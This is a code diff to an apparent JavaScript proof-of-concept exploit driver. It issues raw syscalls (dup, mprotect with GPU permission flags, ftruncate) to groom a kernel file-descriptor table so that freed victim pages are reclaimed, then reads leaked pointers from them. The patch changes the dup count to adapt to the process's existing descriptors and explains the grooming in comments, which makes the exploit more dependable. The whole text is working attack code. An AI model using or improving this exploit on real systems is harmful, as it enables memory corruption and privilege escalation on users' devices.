@@ -724,7 +724,7 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, Number.isInteger(q.d9aCount) ? q.d9aCount : 82), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
@@ -1290,8 +1290,15 @@ function poc_done() {
   if (R === 8) {
     if (q.stop) { p756Sync('P756D', 'stopped'); return false; }
     q.preEndFd = rv('dupPreEnd');
+    // The fdtable doubles at 4096->8192. The victim pages are freed between
+    // d9a and d9b, so d9a must stop exactly at fd 4095 for the 4096-entry
+    // table to retire and reclaim the freed victims. The tuned 82 dups in
+    // d9a assume firstDup=14 (preEndFd=4013); compensate when the process
+    // already holds extra base fds (e.g. firstDup=17 -> preEndFd=4016).
+    q.d9aCount = q.preEndFd > 0 ? Math.max(0, 4095 - q.preEndFd) : 82;
+    q.dupTotalExpected = P756_TOTAL_DUPS - (82 - q.d9aCount);
     const err = p756ReadErrno(v, q);
-    p756Sync('P756D', `preEndFd=${q.preEndFd}|err=${err}`);
+    p756Sync('P756D', `preEndFd=${q.preEndFd}|d9a=${q.d9aCount}|err=${err}`);
     return false;
   }
   if (R === 9) {
@@ -1311,7 +1318,7 @@ function poc_done() {
     const start = q.firstDup;
     const end = q.lastDup;
     const cnt = end - start + 1;
-    q.closeEnabled = (start > 0 && end >= start && cnt === P756_TOTAL_DUPS);
+    q.closeEnabled = (start > 0 && end >= start && cnt === (Number.isInteger(q.dupTotalExpected) ? q.dupTotalExpected : P756_TOTAL_DUPS));
     q.cleanupCur = start; q.cleanupEnd = end;
     const err = p756ReadErrno(v, q);
     const mpc2 = -3, mpg2 = -3, tr2 = -3;
@@ -1327,10 +1334,11 @@ function poc_done() {
     let basePath = 0;
     if (useC2 && c2.cap16k.length > 0) {
       const bp = c2.cap16k[0];
-      const sb = 8 + 14 * 0x30;
+      const firstFd = q.firstDup > 0 ? q.firstDup : 14;
+      const sb = 8 + firstFd * 0x30;
       const fp0 = p756U64(c2.b, bp * P756_SZ + sb);
       if (fp0 > 0x1000n) {
-        tb = { pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [14] };
+        tb = { pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [firstFd] };
         basePath = 1;
       }
     }
